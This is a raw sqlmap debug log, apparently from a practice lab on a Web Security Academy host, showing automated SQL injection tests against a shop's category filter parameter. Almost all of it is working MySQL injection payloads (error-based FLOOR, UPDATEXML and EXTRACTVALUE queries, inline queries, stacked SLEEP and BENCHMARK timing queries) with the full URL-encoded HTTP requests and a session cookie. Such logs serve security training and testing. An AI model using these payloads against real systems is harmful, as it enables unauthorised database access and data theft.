+[12:39:19] [PAYLOAD] Gifts' OR (SELECT 2169 FROM(SELECT COUNT(*),CONCAT(0x717a767a71,(SELECT (ELT(2169=2169,1))),0x71786b7071,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- Dsge
+[12:39:19] [TRAFFIC OUT] HTTP request [#88]:
+GET /filter?category=Gifts%27%20OR%20%28SELECT%202169%20FROM%28SELECT%20COUNT%28%2A%29%2CCONCAT%280x717a767a71%2C%28SELECT%20%28ELT%282169%3D2169%2C1%29%29%29%2C0x71786b7071%2CFLOOR%28RAND%280%29%2A2%29%29x%20FROM%20INFORMATION_SCHEMA.PLUGINS%20GROUP%20BY%20x%29a%29--%20Dsge HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:56] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:56] [DEBUG] skipping test 'MySQL >= 5.0 (inline) error-based - Table name clause (FLOOR)' because the clauses differ from the clause already identified
+[12:39:56] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[12:39:56] [PAYLOAD] Gifts' AND UPDATEXML(3678,CONCAT(0x2e,0x717a767a71,(SELECT (ELT(3678=3678,1))),0x71786b7071),9902)-- ZqxJ
+[12:39:56] [TRAFFIC OUT] HTTP request [#89]:
+GET /filter?category=Gifts%27%20AND%20UPDATEXML%283678%2CCONCAT%280x2e%2C0x717a767a71%2C%28SELECT%20%28ELT%283678%3D3678%2C1%29%29%29%2C0x71786b7071%29%2C9902%29--%20ZqxJ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:11] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:11] [INFO] testing 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[12:40:11] [PAYLOAD] Gifts' OR UPDATEXML(9208,CONCAT(0x2e,0x717a767a71,(SELECT (ELT(9208=9208,1))),0x71786b7071),4352)-- gUwt
+[12:40:11] [TRAFFIC OUT] HTTP request [#90]:
+GET /filter?category=Gifts%27%20OR%20UPDATEXML%289208%2CCONCAT%280x2e%2C0x717a767a71%2C%28SELECT%20%28ELT%289208%3D9208%2C1%29%29%29%2C0x71786b7071%29%2C4352%29--%20gUwt HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:12] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:12] [INFO] testing 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[12:40:12] [PAYLOAD] Gifts' AND ROW(9993,2125)>(SELECT COUNT(*),CONCAT(0x717a767a71,(SELECT (ELT(9993=9993,1))),0x71786b7071,FLOOR(RAND(0)*2))x FROM (SELECT 1523 UNION SELECT 9478 UNION SELECT 3337 UNION SELECT 6418)a GROUP BY x)-- ktMd
+[12:40:12] [TRAFFIC OUT] HTTP request [#91]:
+GET /filter?category=Gifts%27%20AND%20ROW%289993%2C2125%29%3E%28SELECT%20COUNT%28%2A%29%2CCONCAT%280x717a767a71%2C%28SELECT%20%28ELT%289993%3D9993%2C1%29%29%29%2C0x71786b7071%2CFLOOR%28RAND%280%29%2A2%29%29x%20FROM%20%28SELECT%201523%20UNION%20SELECT%209478%20UNION%20SELECT%203337%20UNION%20SELECT%206418%29a%20GROUP%20BY%20x%29--%20ktMd HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:13] [INFO] testing 'MySQL >= 4.1 OR error-based - WHERE or HAVING clause (FLOOR)'
+[12:40:13] [PAYLOAD] Gifts' OR ROW(8832,8338)>(SELECT COUNT(*),CONCAT(0x717a767a71,(SELECT (ELT(8832=8832,1))),0x71786b7071,FLOOR(RAND(0)*2))x FROM (SELECT 1296 UNION SELECT 1285 UNION SELECT 8247 UNION SELECT 6591)a GROUP BY x)-- kiMk
+[12:40:13] [TRAFFIC OUT] HTTP request [#92]:
+GET /filter?category=Gifts%27%20OR%20ROW%288832%2C8338%29%3E%28SELECT%20COUNT%28%2A%29%2CCONCAT%280x717a767a71%2C%28SELECT%20%28ELT%288832%3D8832%2C1%29%29%29%2C0x71786b7071%2CFLOOR%28RAND%280%29%2A2%29%29x%20FROM%20%28SELECT%201296%20UNION%20SELECT%201285%20UNION%20SELECT%208247%20UNION%20SELECT%206591%29a%20GROUP%20BY%20x%29--%20kiMk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:13] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:13] [INFO] testing 'MySQL OR error-based - WHERE or HAVING clause (FLOOR)'
+[12:40:13] [PAYLOAD] -7694
+[12:40:13] [TRAFFIC OUT] HTTP request [#93]:
+GET /filter?category=-7694 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:14] [PAYLOAD] -3454' OR 1 GROUP BY CONCAT(0x717a767a71,(SELECT (CASE WHEN (3611=3611) THEN 1 ELSE 0 END)),0x71786b7071,FLOOR(RAND(0)*2)) HAVING MIN(0)#
+[12:40:14] [TRAFFIC OUT] HTTP request [#94]:
+GET /filter?category=-3454%27%20OR%201%20GROUP%20BY%20CONCAT%280x717a767a71%2C%28SELECT%20%28CASE%20WHEN%20%283611%3D3611%29%20THEN%201%20ELSE%200%20END%29%29%2C0x71786b7071%2CFLOOR%28RAND%280%29%2A2%29%29%20HAVING%20MIN%280%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:15] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:15] [DEBUG] skipping test 'PostgreSQL AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'PostgreSQL OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (IN)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONVERT)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (CONVERT)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONCAT)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (CONCAT)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (XMLType)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (XMLType)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Firebird AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Firebird OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'MonetDB AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'MonetDB OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Vertica AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Vertica OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'InterSystems Cache AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'InterSystems Cache OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'CUBRID AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'CUBRID OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Virtuoso AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Virtuoso OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'IBM DB2 AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'IBM DB2 OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'ClickHouse AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'ClickHouse OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'ClickHouse AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (getSetting)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'H2 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'H2 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Spanner AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Spanner OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'SQLite >= 3.9 OR error-based - WHERE or HAVING clause (JSON path)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Presto AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (PARSE_DATA_SIZE)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Presto OR error-based - WHERE or HAVING clause (PARSE_DATA_SIZE)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [INFO] testing 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[12:40:15] [PAYLOAD] Gifts' PROCEDURE ANALYSE(EXTRACTVALUE(9759,CONCAT(0x5c,0x717a767a71,(SELECT (CASE WHEN (9759=9759) THEN 1 ELSE 0 END)),0x71786b7071)),1)-- zLkN
+[12:40:15] [TRAFFIC OUT] HTTP request [#95]:
+GET /filter?category=Gifts%27%20PROCEDURE%20ANALYSE%28EXTRACTVALUE%289759%2CCONCAT%280x5c%2C0x717a767a71%2C%28SELECT%20%28CASE%20WHEN%20%289759%3D9759%29%20THEN%201%20ELSE%200%20END%29%29%2C0x71786b7071%29%29%2C1%29--%20zLkN HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:15] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:15] [INFO] testing 'MySQL >= 5.5 error-based - Parameter replace (BIGINT UNSIGNED)'
+[12:40:15] [INFO] testing 'MySQL >= 5.5 error-based - Parameter replace (EXP)'
+[12:40:15] [INFO] testing 'MySQL >= 5.6 error-based - Parameter replace (GTID_SUBSET)'
+[12:40:15] [INFO] testing 'MySQL >= 5.7.8 error-based - Parameter replace (JSON_KEYS)'
+[12:40:15] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[12:40:15] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (UPDATEXML)'
+[12:40:15] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (EXTRACTVALUE)'
+[12:40:15] [DEBUG] skipping test 'PostgreSQL error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'PostgreSQL error-based - Parameter replace (GENERATE_SERIES)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Parameter replace (integer column)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Firebird error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'IBM DB2 error-based - Parameter replace' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.5 error-based - ORDER BY, GROUP BY clause (BIGINT UNSIGNED)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.5 error-based - ORDER BY, GROUP BY clause (EXP)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.6 error-based - ORDER BY, GROUP BY clause (GTID_SUBSET)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.7.8 error-based - ORDER BY, GROUP BY clause (JSON_KEYS)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.0 error-based - ORDER BY, GROUP BY clause (FLOOR)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (EXTRACTVALUE)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (UPDATEXML)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'MySQL >= 4.1 error-based - ORDER BY, GROUP BY clause (FLOOR)' because the clauses differ from the clause already identified
+[12:40:15] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause (GENERATE_SERIES)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - ORDER BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Oracle error-based - ORDER BY, GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Firebird error-based - ORDER BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'IBM DB2 error-based - ORDER BY clause' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server error-based - Stacking (RAISERROR)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:15] [INFO] testing 'Generic inline queries'
+[12:40:15] [PAYLOAD] (SELECT CONCAT(CONCAT('qzvzq',(CASE WHEN (1802=1802) THEN '1' ELSE '0' END)),'qxkpq'))
+[12:40:15] [TRAFFIC OUT] HTTP request [#96]:
+GET /filter?category=%28SELECT%20CONCAT%28CONCAT%28%27qzvzq%27%2C%28CASE%20WHEN%20%281802%3D1802%29%20THEN%20%271%27%20ELSE%20%270%27%20END%29%29%2C%27qxkpq%27%29%29 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:16] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:16] [INFO] testing 'MySQL inline queries'
+[12:40:16] [PAYLOAD] (SELECT CONCAT(0x717a767a71,(ELT(4925=4925,1)),0x71786b7071))
+[12:40:16] [TRAFFIC OUT] HTTP request [#97]:
+GET /filter?category=%28SELECT%20CONCAT%280x717a767a71%2C%28ELT%284925%3D4925%2C1%29%29%2C0x71786b7071%29%29 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:17] [DEBUG] skipping test 'PostgreSQL inline queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase inline queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:17] [DEBUG] skipping test 'Oracle inline queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:17] [DEBUG] skipping test 'SQLite inline queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:17] [DEBUG] skipping test 'Firebird inline queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:17] [DEBUG] skipping test 'ClickHouse inline queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:17] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'
+[12:40:17] [PAYLOAD] Gifts';SELECT SLEEP(5)#
+[12:40:17] [CRITICAL] considerable lagging has been detected in connection response(s). Please use as high value for option '--time-sec' as possible (e.g. 10 or more)
+[12:40:17] [TRAFFIC OUT] HTTP request [#98]:
+GET /filter?category=Gifts%27%3BSELECT%20SLEEP%285%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:17] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:17] [INFO] testing 'MySQL >= 5.0.12 stacked queries'
+[12:40:17] [PAYLOAD] Gifts';SELECT SLEEP(5)-- Yzml
+[12:40:17] [TRAFFIC OUT] HTTP request [#99]:
+GET /filter?category=Gifts%27%3BSELECT%20SLEEP%285%29--%20Yzml HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:18] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:18] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)'
+[12:40:18] [PAYLOAD] Gifts';(SELECT * FROM (SELECT(SLEEP(5)))dRNZ)#
+[12:40:18] [TRAFFIC OUT] HTTP request [#100]:
+GET /filter?category=Gifts%27%3B%28SELECT%20%2A%20FROM%20%28SELECT%28SLEEP%285%29%29%29dRNZ%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:18] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:18] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'
+[12:40:18] [PAYLOAD] Gifts';(SELECT * FROM (SELECT(SLEEP(5)))kwun)-- wMDg
+[12:40:18] [TRAFFIC OUT] HTTP request [#101]:
+GET /filter?category=Gifts%27%3B%28SELECT%20%2A%20FROM%20%28SELECT%28SLEEP%285%29%29%29kwun%29--%20wMDg HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:19] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:19] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)'
+[12:40:19] [PAYLOAD] Gifts';SELECT BENCHMARK(5000000,MD5(0x7a6e4751))#
+[12:40:19] [TRAFFIC OUT] HTTP request [#102]:
+GET /filter?category=Gifts%27%3BSELECT%20BENCHMARK%285000000%2CMD5%280x7a6e4751%29%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:20] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:20] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK)'
+[12:40:20] [PAYLOAD] Gifts';SELECT BENCHMARK(5000000,MD5(0x4d764c4c))-- LITX
+[12:40:20] [TRAFFIC OUT] HTTP request [#103]:
+GET /filter?category=Gifts%27%3BSELECT%20BENCHMARK%285000000%2CMD5%280x4d764c4c%29%29--%20LITX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:40:20] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:40:20] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries (comment)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query - comment)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc - comment)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (comment)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE - comment)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
+[12:40:20] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE)' because the heuristic tests showed that the back-end DBMS could be 'MySQL'
